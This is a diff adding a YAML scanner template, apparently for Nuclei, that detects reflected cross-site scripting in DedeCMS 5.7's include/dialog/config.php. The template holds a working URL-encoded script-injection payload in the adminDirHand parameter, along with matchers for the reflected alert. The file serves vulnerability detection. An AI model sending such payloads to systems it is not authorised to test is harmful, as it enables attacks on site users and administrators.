@@ -1,0 +1,27 @@
+id: dedecms-config-xss
+info:
+  name: DedeCMS 5.7 - Cross-Site Scripting
+  severity: high
+  tags:
+  - dedecms
+  - xss
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/include/dialog/config.php?adminDirHand=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - location='../../</script><script>alert(document.domain)</script>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
